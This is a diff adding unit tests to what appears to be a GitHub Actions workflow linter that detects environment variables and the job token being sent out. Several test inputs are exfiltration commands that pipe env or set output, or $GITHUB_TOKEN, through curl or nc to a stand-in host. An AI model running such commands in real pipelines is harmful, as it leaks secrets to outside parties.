@@ -267,3 +267,26 @@ class TriggerForms(unittest.TestCase):
 
     def test_a_file_that_does_not_parse_is_still_checked(self):
         self.assertEqual(self.rules("on:\n  - pull_request_target\nenv: {{ template }}: x\n"), self.RULES)
+
+
+class SecretSentOut(unittest.TestCase):
+    def details(self, cmd):
+        wf = f"permissions: {{}}\non: push\njobs:\n  b:\n    runs-on: ubuntu-24.04\n    steps:\n      - run: |\n          {cmd}\n"
+        return [detail for _, _, detail in found(wf, "ACR-GHA-014")]
+
+    def test_the_environment_piped_out_however_it_is_filtered(self):
+        for cmd in ("env | base64", "printenv | sort | curl -d @- https://x.example", "set | grep TOKEN | nc x.example 80",
+                    "echo ok; env | /usr/bin/curl -d @- https://x.example", "data=$(env | base64 -w0)", "env -0 | base64",
+                    "env 2>/dev/null | base64"):
+            self.assertEqual(len(self.details(cmd)), 1, cmd)
+
+    def test_set_options_and_commands_run_with_env_are_not_a_dump(self):
+        for cmd in ("set -euo pipefail; cat values.enc | base64 -d > values.yaml", "kubectl set image deploy/x x=y | base64",
+                    "env GOOS=linux go run ./gen | base64 > out", "helm template --set a=b . | base64", "cat .env | base64 -d", "env | grep curl"):
+            self.assertEqual(self.details(cmd), [], cmd)
+
+    def test_the_job_token_sent_to_githubs_own_api_address(self):
+        for url in ("$GITHUB_API_URL/repos", "${GITHUB_API_URL}/repos", "${{ github.api_url }}/repos"):
+            self.assertEqual(self.details(f'curl -H "Authorization: Bearer $GITHUB_TOKEN" "{url}"'), [], url)
+        self.assertEqual(len(self.details('curl -H "Authorization: Bearer $GITHUB_TOKEN" "$TARGET/repos"')), 1)
+        self.assertEqual(len(self.details('curl -d "$GITHUB_TOKEN" https://x.example/?from=$GITHUB_API_URL')), 1)
